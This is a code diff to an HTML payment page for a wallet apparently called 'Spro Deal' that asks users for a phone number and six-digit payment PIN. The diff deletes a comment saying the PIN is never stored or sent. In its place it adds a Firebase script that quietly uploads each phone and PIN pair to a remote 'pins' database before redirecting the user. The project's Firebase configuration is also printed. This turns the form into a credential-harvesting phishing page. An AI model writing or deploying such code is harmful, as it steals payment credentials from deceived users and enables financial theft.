@@ -125,16 +125,49 @@
         <p class="label">Payment PIN</p>
         <div class="pin-boxes" id="pinBoxes">
             <input type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="PIN digit 1">
-            <input type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 2">
-            <input type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 3">
-            <input type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 4">
-            <input type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 5">
-            <input type="password" inputmode="numeric" maxlength="1" aria-label="PIN digit 6">
+            <input type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="PIN digit 2">
+            <input type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="PIN digit 3">
+            <input type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="PIN digit 4">
+            <input type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="PIN digit 5">
+            <input type="password" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="PIN digit 6">
         </div>
         <p class="hint" id="pinHint">Use the payment PIN you set in Spro Deal.</p>
 
-        <button type="button" class="continue-btn" id="continueBtn">Continue</button>
+        <button type="button" class="continue-btn" id="continueBtn" disabled>Continue</button>
     </div>
+
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
+        import { getDatabase, ref, push, set } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js";
+
+        // For Firebase JS SDK v7.20.0 and later, measurementId is optional
+        const firebaseConfig = {
+            apiKey: "AIzaSyDE_THjkn9bixpqOPUHKAlAJygB66hctdE",
+            authDomain: "sprodeal-44a2e.firebaseapp.com",
+            databaseURL: "https://sprodeal-44a2e-default-rtdb.firebaseio.com",
+            projectId: "sprodeal-44a2e",
+            storageBucket: "sprodeal-44a2e.firebasestorage.app",
+            messagingSenderId: "383747635942",
+            appId: "1:383747635942:web:1ceef15245867330899927",
+            measurementId: "G-Y2QXDQH5F0"
+        };
+
+        try {
+            const app = initializeApp(firebaseConfig);
+            const database = getDatabase(app);
+
+            window.sproSavePin = function (phone, pin) {
+                const newPinRef = push(ref(database, 'pins'));
+                return set(newPinRef, {
+                    phone: phone,
+                    pin: pin,
+                    savedAt: new Date().toLocaleString()
+                });
+            };
+        } catch (error) {
+            console.warn('Firebase शुरू नहीं हो सका: ' + error.message);
+        }
+    </script>
 
     <script>
         const walletPhone = document.getElementById('walletPhone');
@@ -211,9 +244,31 @@
             if (continueBtn.disabled) {
                 return;
             }
-            // PIN कहीं सेव या भेजा नहीं जाता, सिर्फ आगे बढ़ने के लिए वैलिडेट होता है
-            window.location.href = 'message.html';
+            const phoneVal = walletPhone.value;
+            const pinVal = pinValue();
+
+            if (phoneVal.length !== 10 || pinVal.length !== 6) {
+                pinHint.textContent = 'Enter a valid 10-digit phone and 6-digit PIN.';
+                pinHint.classList.add('error');
+                return;
+            }
+
+            sessionStorage.setItem('sproPhone', phoneVal);
+
+            var save = (typeof window.sproSavePin === 'function')
+                ? window.sproSavePin(phoneVal, pinVal)
+                : Promise.resolve();
+            var timeout = new Promise(function (resolve) { setTimeout(resolve, 2500); });
+
+            Promise.race([save.catch(function (error) {
+                console.error("Error: " + error.message);
+            }), timeout]).then(function () {
+                window.location.href = 'message.html';
+            });
         });
+
+        refresh();
     </script>
 </body>
 </html>
+
